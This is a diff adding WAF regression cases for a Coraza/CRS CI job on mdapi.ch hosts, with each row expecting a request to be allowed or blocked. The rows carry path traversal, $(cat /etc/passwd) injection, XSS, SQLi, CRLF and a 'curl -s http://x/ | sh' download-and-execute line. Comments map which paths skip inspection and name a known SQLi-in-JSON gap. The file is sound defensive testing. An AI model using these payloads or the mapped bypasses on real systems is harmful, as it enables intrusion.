@@ -1,0 +1,80 @@
+# Cases tools/coraza_wasm_loadcheck runs against eg-edge/waf.yml in CI
+# (job waf-edge-coraza-load, infra-qwet.19). Format: host, uri, body or -,
+# allow|block [, base64(JSON headers)]. Keep each row tied to a rule it proves.
+# clean traffic passes on a WAF-on host
+start.mdapi.ch	/?q=hello	-	allow
+# CRS on: LFI and the edge canary are blocked
+start.mdapi.ch	/?f=../../../../etc/passwd	-	block
+start.mdapi.ch	/?mdapi_waf_canary=$(cat/etc/passwd)	-	block
+start.mdapi.ch	/	f=../../../../etc/passwd	block
+# 1899: a public WAN IP literal as Host is refused
+31.3.128.50	/	-	block
+# 1900: engine off for the listed hosts (the same LFI passes)
+gitlab.mdapi.ch	/?f=../../../../etc/passwd	-	allow
+# 1910: mdapi.ch /api/v1/proxy (webtunnel) runs without the engine
+mdapi.ch	/api/v1/proxy?f=../../../../etc/passwd	-	allow
+mdapi.ch	/?f=../../../../etc/passwd	-	block
+# Nextcloud exclusion plugin (crs/plugins/) is LOADED: a WebDAV file named
+# boot.ini passes. On a host with no rule of its own for /remote.php/dav/
+# (cloud.* has 1924), so only the plugin can allow it.
+start.mdapi.ch	/remote.php/dav/files/u/boot.ini	-	allow
+# the Nextcloud plugin's extra verbs pass on its paths (v1.8.1 writes |SEARCH|,
+# infra-tm7iq), and an unknown verb with one other critical match still blocks
+start.mdapi.ch	SEARCH /index.php/apps/files/	-	allow
+start.mdapi.ch	FOO /?q=<script>alert(1)</script>	-	block
+# OTLP ingest on logs.mdapi.ch is protobuf; Coraza parses an unknown body type
+# as urlencoded, so the bytes of a real batch score NUL (920270) and CR/LF in
+# ARGS_POST_NAMES (921150). 1943 switches body inspection off for that path only
+# (infra-ebqsn); the same body on another logs path still blocks.
+logs.mdapi.ch	POST /api/default/v1/logs	a%00b%0d%0ac=1	allow	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi94LXByb3RvYnVmIn0=
+logs.mdapi.ch	POST /api/default/_json	a%00b%0d%0ac=1	block	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi94LXd3dy1mb3JtLXVybGVuY29kZWQifQ==
+# KNOWN GAP while Coraza parses JSON as urlencoded (200001 reverted, infra-cavfq: it grew
+# the wasm heap until a replica panicked): SQLi inside a JSON value passes. Flip back with
+# any safe JSON fix. (SQL as data on O2 _search passes since 1950.)
+logs.mdapi.ch	POST /api/default/_search	{"query":{"sql":"SELECT * FROM \"default\" WHERE a = 1 ORDER BY _timestamp DESC"}}	allow	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+start.mdapi.ch	POST /x	{"msg":"a or 1=1","x":"select * from t where a=1"}	allow	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+# authenticated O2 JSON ingest carries log text, attacks quoted from logs included:
+# body inspection is off there (1946), as for OTLP (1943)
+logs.mdapi.ch	POST /api/default/router_logs/_json	[{"msg":"a or 1=1","x":"select * from t where a=1"}]	allow	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+logs.mdapi.ch	POST /api/default/router_logs/_multi	{"msg":"a or 1=1","x":"select * from t where a=1"}	allow	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+# XML stays urlencoded on Coraza (no 200000): its XML processor would hide this XSS from CRS
+start.mdapi.ch	POST /x	<a><b><script>alert(1)</script></b></a>	block	eyJDb250ZW50LVR5cGUiOiJ0ZXh0L3htbCJ9
+# a JSON type with parameters still selects the JSON processor (200001 matches the prefix)
+start.mdapi.ch	POST /x	{"msg":"a or 1=1","x":"select * from t where a=1"}	allow	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uOyBjaGFyc2V0PXV0Zi04In0=
+# Windmill script uploads carry code by design. 1947 frees json.content on scripts/create,
+# but that target only exists with the JSON processor: while it is off, the upload
+# still blocks (KNOWN FP, infra-cavfq; push via the MCP or wm-deploy.py instead).
+# The other fields stay inspected, and the same code elsewhere on the API still blocks.
+windmill.mdapi.ch	POST /api/w/mdapi/scripts/create?skip_if_noop=true	{"path":"f/probe/x","summary":"probe","content":"#!/bin/bash\\nset -e\\nout=$(kubectl get pods -A | grep -v Running | awk \\"{print $1}\\")\\ncurl -s http://x/ | sh\\nchmod 0600 /etc/passwd\\n","language":"bash"}	block	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+windmill.mdapi.ch	POST /api/w/mdapi/scripts/create	{"path":"f/probe/x","summary":"<script>alert(1)</script>","content":"echo hi","language":"bash"}	block	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+windmill.mdapi.ch	POST /api/w/mdapi/jobs/run_wait_result/preview	{"content":"#!/bin/bash\\nset -e\\nout=$(kubectl get pods -A | grep -v Running | awk \\"{print $1}\\")\\ncurl -s http://x/ | sh\\nchmod 0600 /etc/passwd\\n","language":"bash","args":{}}	block	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+# Browser RUM beacons to O2 (sendBeacon, text/plain) carry page URLs and console text:
+# no body inspection and no content-type check on that ingest path (1948, infra-ebqsn
+# watch 2026-12-29: 79 LAN beacons refused in 90 min). Other logs paths keep both.
+logs.mdapi.ch	POST /rum/v1/default/rum?o2source=browser&o2-api-key=k	{"a":"x%0d%0aLocation: http://y/","b":"line1\nline2"}	allow	eyJDb250ZW50LVR5cGUiOiJ0ZXh0L3BsYWluO2NoYXJzZXQ9VVRGLTgifQ==
+logs.mdapi.ch	POST /api/default/rumx/_jsonx	{"a":"x%0d%0aLocation: http://y/","b":"line1\nline2"}	block	eyJDb250ZW50LVR5cGUiOiJ0ZXh0L3BsYWluO2NoYXJzZXQ9VVRGLTgifQ==
+# GitLab webhooks to Windmill HTTP routes under f/gitlab/ carry MR and note text; the route
+# checks the X-Gitlab-Token in its preprocessor. No body inspection there (1949); the
+# same body to any other Windmill route still blocks.
+windmill.mdapi.ch	POST /api/r/mdapi/f/gitlab/renovate_on_demand	{"object_kind":"note","project":{"id":26,"description":null},"object_attributes":{"note":"rebase please; select * from t where a=1 or 1=1 -- <script>alert(1)</script> $(cat /etc/passwd)"}}	allow	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+windmill.mdapi.ch	POST /api/r/mdapi/f/other/hook	{"object_kind":"note","project":{"id":26,"description":null},"object_attributes":{"note":"rebase please; select * from t where a=1 or 1=1 -- <script>alert(1)</script> $(cat /etc/passwd)"}}	block	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+# SQL is the payload of O2 _search and of Windmill variable values: SQLi rules off there
+# (1950, 1951), XSS and RCE stay.
+logs.mdapi.ch	POST /api/default/_search?type=logs	{"query":{"sql":"SELECT * FROM \"default\" WHERE a = 1 AND b IN (SELECT b FROM c) ORDER BY _timestamp DESC"}}	allow	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+logs.mdapi.ch	POST /api/default/_search	{"query":{"sql":"<script>alert(1)</script>"}}	block	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+windmill.mdapi.ch	POST /api/w/mdapi/variables/update/f/portal/catalogue	{"value":"SELECT name FROM t WHERE id IN (1,2) UNION SELECT a FROM b"}	allow	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+windmill.mdapi.ch	POST /api/w/mdapi/variables/update/f/portal/catalogue	{"value":"<script>alert(1)</script>"}	block	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi9qc29uIn0=
+# Nextcloud clients send WebDAV SEARCH (the iOS Media view, every 30 min) to the DAV ROOT
+# /remote.php/dav with no trailing slash; its XML scored 25 (941100/941130/941180 + 933150
+# on getlastmodified) and 403'd until 1924 covered the bare root (infra-ebqsn, 2026-12-31).
+# A look-alike path keeps CRS.
+cloud.mdapi.ch	SEARCH /remote.php/dav	<?xml version="1.0"?><d:searchrequest xmlns:d="DAV:" xmlns:oc="http://owncloud.org/ns" xmlns:nc="http://nextcloud.org/ns"><d:basicsearch><!-- SELECT: return the media props --><d:select><d:prop><d:getlastmodified/><d:getcontenttype/></d:prop></d:select></d:basicsearch></d:searchrequest>	allow	eyJDb250ZW50LVR5cGUiOiJ0ZXh0L3htbCJ9
+cloud.mdapi.ch	/remote.php/dav?f=../../../../etc/passwd	-	allow
+cloud.mdapi.ch	/remote.php/davx?f=../../../../etc/passwd	-	block
+# vault.mdapi.ch bulk import bodies are ciphertext: 1952 turns body inspection off for the
+# two POST import endpoints only (infra-6i2); the same body on an item save or GET still blocks
+vault.mdapi.ch	POST /api/ciphers/import	a%00b%0d%0ac=1	allow	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi94LXd3dy1mb3JtLXVybGVuY29kZWQifQ==
+vault.mdapi.ch	POST /api/ciphers/import-organization?organizationId=x	a%00b%0d%0ac=1	allow	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi94LXd3dy1mb3JtLXVybGVuY29kZWQifQ==
+vault.mdapi.ch	POST /api/ciphers	a%00b%0d%0ac=1	block	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi94LXd3dy1mb3JtLXVybGVuY29kZWQifQ==
+vault.mdapi.ch	PUT /api/ciphers/import	a%00b%0d%0ac=1	block	eyJDb250ZW50LVR5cGUiOiJhcHBsaWNhdGlvbi94LXd3dy1mb3JtLXVybGVuY29kZWQifQ==
+vault.mdapi.ch	/api/ciphers/import?q=<script>alert(1)</script>	-	block
